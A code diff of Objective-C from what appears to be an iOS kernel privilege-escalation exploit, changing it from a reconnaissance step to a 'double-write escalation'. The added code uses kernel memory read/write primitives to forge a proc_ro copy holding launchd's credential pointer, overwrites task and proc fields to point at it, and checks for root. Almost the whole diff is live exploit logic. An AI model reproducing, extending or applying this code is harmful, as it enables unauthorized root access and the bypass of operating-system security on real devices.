@@ -1646,16 +1646,17 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
         @"B1 SKIP scratch test (v89: proven 5x, saves ~6 ops) scratch=%#llx",
         scratch]];
 
-    // v101: B1b — read-only reconnaissance (zero writes)
-    // A: dump proc_ro 0x100 B + cross-refs
-    // T1: dump task (proc_ro+0x08) 0x400 B — search for cached p_ro
-    // T2: dump proc 0x800 B — search for second p_ro copy
+    // v102: B1b — double-write escalation
+    // 1: copy proc_ro to scratch with launchd ucred (15 nz + zero +0x28)
+    // 2: sync write task+0x3c8 (cache FIRST)
+    // 3: sync write proc+0x18
+    // 4: check uid/euid/gid/egid
     BOOL escalated = NO;
     BOOL heapWriteOK = YES;
-    if (p && [self chainLooksLikeKernelPointer:myUcred]) {
+    if (p && [self chainLooksLikeKernelPointer:myUcred] && krw_is_f2b_available()) {
 
-        // ===== A: Dump proc_ro =====
-        [self writeRunLog:@"PRRO_SYNC PART_A — dump proc_ro"];
+        // ===== A: Dump proc_ro (need buffer for copy) =====
+        [self writeRunLog:@"PRRO_SYNC — dump proc_ro"];
         uint8_t proBuf[0x100];
         memset(proBuf, 0, sizeof(proBuf));
         krw_kreadbuf(myProcRo, proBuf, sizeof(proBuf));
@@ -1666,97 +1667,111 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
             if (val != 0) {
                 proNZ++;
                 [self writeRunLog:[NSString stringWithFormat:
-                    @"PRRO_SYNC +%#x = %#llx%@",
-                    off, val, (off % 16 == 0) ? @" [A]" : @""]];
+                    @"PRRO_SYNC +%#x = %#llx", off, val]];
             }
         }
         [self writeRunLog:[NSString stringWithFormat:
-            @"PRRO_SYNC nonzero=%d proc_ro=%#llx", proNZ, myProcRo]];
+            @"PRRO_SYNC nonzero=%d", proNZ]];
 
-        // Cross-refs: proc_ro+0x00 = proc? proc_ro+0x08 = task?
-        uint64_t pro00 = 0, pro08 = 0;
-        memcpy(&pro00, proBuf, 8);
-        memcpy(&pro08, proBuf + 8, 8);
-        uint64_t p18val = 0;
-        krw_kreadbuf(p + 0x18, &p18val, sizeof(p18val));
-        uint64_t procTask = 0;
-        krw_kreadbuf(p + 0x768, &procTask, sizeof(procTask));
+        // Get addresses + verify cache
+        uint64_t taskAddr = 0;
+        memcpy(&taskAddr, proBuf + 0x08, 8);
+        uint64_t p18orig = 0;
+        krw_kreadbuf(p + 0x18, &p18orig, sizeof(p18orig));
+        uint64_t t3c8orig = 0;
+        if ([self chainLooksLikeKernelPointer:taskAddr])
+            krw_kreadbuf(taskAddr + 0x3c8, &t3c8orig, sizeof(t3c8orig));
         [self writeRunLog:[NSString stringWithFormat:
-            @"REF_SYNC proc_ro+0=%#llx proc=%#llx match=%d",
-            pro00, p, (pro00 == p) ? 1 : 0]];
-        [self writeRunLog:[NSString stringWithFormat:
-            @"REF_SYNC proc_ro+8=%#llx proc+0x768=%#llx match=%d",
-            pro08, procTask, (pro08 == procTask) ? 1 : 0]];
-        [self writeRunLog:[NSString stringWithFormat:
-            @"REF_SYNC proc+0x18=%#llx myProcRo=%#llx match=%d",
-            p18val, myProcRo, (p18val == myProcRo) ? 1 : 0]];
+            @"REF_SYNC task=%#llx p18=%#llx t3c8=%#llx tri=%d",
+            taskAddr, p18orig, t3c8orig,
+            (p18orig == myProcRo && t3c8orig == myProcRo) ? 1 : 0]];
 
-        // ===== T1: Dump task 0x400 B =====
-        uint64_t taskAddr = pro08;
-        [self writeRunLog:[NSString stringWithFormat:
-            @"TASK_SYNC — dumping task %#llx (0x400 B)", taskAddr]];
-
-        if ([self chainLooksLikeKernelPointer:taskAddr]) {
-            uint8_t taskBuf[0x400];
-            memset(taskBuf, 0, sizeof(taskBuf));
-            krw_kreadbuf(taskAddr, taskBuf, sizeof(taskBuf));
-
-            [self writeRunLog:[NSString stringWithFormat:
-                @"TASK_SYNC targets: p_ro=%#llx p18=%#llx proc=%#llx ucred=%#llx",
-                myProcRo, p18val, p, myUcred]];
-
-            int tNZ = 0, fPR = 0, fP = 0, fU = 0;
-            for (int off = 0; off < 0x400; off += 8) {
-                uint64_t val;
-                memcpy(&val, taskBuf + off, 8);
-                if (val == 0) continue;
-                tNZ++;
-                NSString *tag = @"";
-                if (val == myProcRo || val == p18val)
-                    { tag = @" ***P_RO***"; fPR++; }
-                else if (val == p) { tag = @" ***PROC***"; fP++; }
-                else if (val == myUcred) { tag = @" ***UCRED***"; fU++; }
-                if (tNZ <= 80 || [tag length] > 0)
-                    [self writeRunLog:[NSString stringWithFormat:
-                        @"TASK_SYNC +%#x = %#llx%@", off, val, tag]];
-            }
-            [self writeRunLog:[NSString stringWithFormat:
-                @"TASK_SYNC summary nz=%d p_ro=%d proc=%d ucred=%d",
-                tNZ, fPR, fP, fU]];
+        // ===== Step 1: Copy proc_ro to scratch + launchd ucred =====
+        uint64_t fakePR = scratch;
+        if (![self chainLooksLikeKernelPointer:taskAddr] ||
+            ![self chainLooksLikeKernelPointer:launchdUcred] ||
+            p18orig != myProcRo || t3c8orig != myProcRo) {
+            [self writeRunLog:@"COPY_SYNC SKIP — preconditions failed"];
         } else {
-            [self writeRunLog:@"TASK_SYNC SKIP — bad task pointer"];
-        }
+            [self writeRunLog:[NSString stringWithFormat:
+                @"COPY_SYNC fake=%#llx launchd_ucred=%#llx", fakePR, launchdUcred]];
+            int nW = 0;
+            for (int off = 0; off < 0x100; off += 8) {
+                uint64_t want;
+                memcpy(&want, proBuf + off, 8);
+                if (off == 0x30) want = launchdUcred;
+                if (want != 0) {
+                    krw_kwrite64_f2b(fakePR + off, want);
+                    nW++;
+                }
+            }
+            krw_kwrite64_f2b(fakePR + 0x28, 0);
+            nW++;
+            [self writeRunLog:[NSString stringWithFormat:@"COPY_SYNC %d writes", nW]];
 
-        // ===== T2: Dump proc 0x800 B =====
-        [self writeRunLog:@"PROC_SYNC — dumping proc 0x800 B"];
-        uint8_t procBuf[0x800];
-        memset(procBuf, 0, sizeof(procBuf));
-        krw_kreadbuf(p, procBuf, sizeof(procBuf));
+            uint64_t v30 = 0;
+            krw_kreadbuf(fakePR + 0x30, &v30, sizeof(v30));
+            [self writeRunLog:[NSString stringWithFormat:
+                @"COPY_SYNC +0x30=%#llx match=%d", v30, (v30 == launchdUcred) ? 1 : 0]];
 
-        int pNZ = 0, pFPR = 0;
-        for (int off = 0; off < 0x800; off += 8) {
-            uint64_t val;
-            memcpy(&val, procBuf + off, 8);
-            if (val == 0) continue;
-            pNZ++;
-            NSString *tag = @"";
-            if (val == myProcRo || val == p18val)
-                { tag = @" ***P_RO***"; pFPR++; }
-            else if (val == taskAddr) { tag = @" ***TASK***"; }
-            else if (val == myUcred) { tag = @" ***UCRED***"; }
-            if (pNZ <= 100 || [tag length] > 0)
+            if (v30 != launchdUcred) {
+                [self writeRunLog:@"COPY_SYNC ABORT — verify failed"];
+            } else {
+                // ===== Step 2: Write task+0x3c8 (cache FIRST) =====
                 [self writeRunLog:[NSString stringWithFormat:
-                    @"PROC_SYNC +%#x = %#llx%@", off, val, tag]];
-        }
-        [self writeRunLog:[NSString stringWithFormat:
-            @"PROC_SYNC summary nz=%d p_ro_hits=%d (incl +0x18)",
-            pNZ, pFPR]];
+                    @"W1_SYNC BEFORE task+0x3c8 <- %#llx", fakePR]];
+                int ws1 = krw_kwrite64_f2b(taskAddr + 0x3c8, fakePR);
+                [self writeRunLog:[NSString stringWithFormat:
+                    @"W1_SYNC AFTER ws=%d", ws1]];
+                uint64_t t3c8new = 0;
+                krw_kreadbuf(taskAddr + 0x3c8, &t3c8new, sizeof(t3c8new));
+                [self writeRunLog:[NSString stringWithFormat:
+                    @"W1_SYNC rb=%#llx match=%d", t3c8new, (t3c8new == fakePR) ? 1 : 0]];
 
+                // ===== Step 3: Write proc+0x18 =====
+                [self writeRunLog:[NSString stringWithFormat:
+                    @"W2_SYNC BEFORE proc+0x18 <- %#llx", fakePR]];
+                int ws2 = krw_kwrite64_f2b(p + 0x18, fakePR);
+                [self writeRunLog:[NSString stringWithFormat:
+                    @"W2_SYNC AFTER ws=%d", ws2]];
+                uint64_t p18new = 0;
+                krw_kreadbuf(p + 0x18, &p18new, sizeof(p18new));
+                uint64_t t3c8chk = 0;
+                krw_kreadbuf(taskAddr + 0x3c8, &t3c8chk, sizeof(t3c8chk));
+                [self writeRunLog:[NSString stringWithFormat:
+                    @"W2_SYNC p18=%#llx t3c8=%#llx both=%d",
+                    p18new, t3c8chk,
+                    (p18new == fakePR && t3c8chk == fakePR) ? 1 : 0]];
+
+                // ===== Step 4: Check credentials =====
+                uint32_t nu = (uint32_t)getuid();
+                uint32_t ne = (uint32_t)geteuid();
+                uint32_t ng = (uint32_t)getgid();
+                uint32_t neg = (uint32_t)getegid();
+                [self writeRunLog:[NSString stringWithFormat:
+                    @"CRED_SYNC uid=%u euid=%u gid=%u egid=%u", nu, ne, ng, neg]];
+
+                if (nu == 0 || ne == 0) {
+                    [self writeRunLog:@"CRED_SYNC ===== ROOT ====="];
+                    escalated = YES;
+                } else {
+                    [self writeRunLog:@"CRED_SYNC uid unchanged — restoring"];
+                    krw_kwrite64_f2b(taskAddr + 0x3c8, p18orig);
+                    krw_kwrite64_f2b(p + 0x18, p18orig);
+                    uint64_t rp = 0, rt = 0;
+                    krw_kreadbuf(p + 0x18, &rp, sizeof(rp));
+                    krw_kreadbuf(taskAddr + 0x3c8, &rt, sizeof(rt));
+                    [self writeRunLog:[NSString stringWithFormat:
+                        @"CRED_SYNC restored p18=%#llx t3c8=%#llx ok=%d",
+                        rp, rt, (rp == p18orig && rt == p18orig) ? 1 : 0]];
+                }
+            }
+        }
     } else {
-        [self writeRunLog:@"B1b_SYNC SKIP no proc/ucred"];
+        [self writeRunLog:@"B1b_SYNC SKIP no proc/ucred or no f2b"];
     }
     [self append:[NSString stringWithFormat:
-        @"B1b v101: recon escalated=%d proc=%#llx",
+        @"B1b v102: double-write escalated=%d proc=%#llx",
         escalated ? 1 : 0, p]];
 
     // B2: Choose escalation target (kernel_task PID 0 preferred, launchd PID 1 fallback)
@@ -1791,13 +1806,13 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
     int writeStatus = KRWStatusInvalidArgument;
     BOOL socketActive = krw_is_socket_carrier_active();
     BOOL f2bReady = krw_is_f2b_available();
-    [self writeRunLog:@"B3_SYNC SKIP v101 (recon in B1b)"];
-    [self append:@"B3 SKIP (v101: recon in B1b)"];
+    [self writeRunLog:@"B3_SYNC SKIP v102 (escalation in B1b)"];
+    [self append:@"B3 SKIP (v102: escalation in B1b)"];
 
     // v97: B3b SKIPPED — proc_ro is ZONE_RO (confirmed: v96 B3b killed device,
     // plus XNU source shows proc_ro is in a read-only zone like ucred).
-    [self writeRunLog:@"B3b_SYNC SKIP v101 — proc_ro is ZONE_RO (v96+v98 deaths)"];
-    [self append:@"B3b SKIP (v101: proc_ro ZONE_RO, v96+v98 deaths)"];
+    [self writeRunLog:@"B3b_SYNC SKIP v102 — proc_ro is ZONE_RO (v96+v98 deaths)"];
+    [self append:@"B3b SKIP (v102: proc_ro ZONE_RO, v96+v98 deaths)"];
 
     [self append:[NSString stringWithFormat:
         @"=== PHASE B COMPLETE === escalated=%d", escalated ? 1 : 0]];
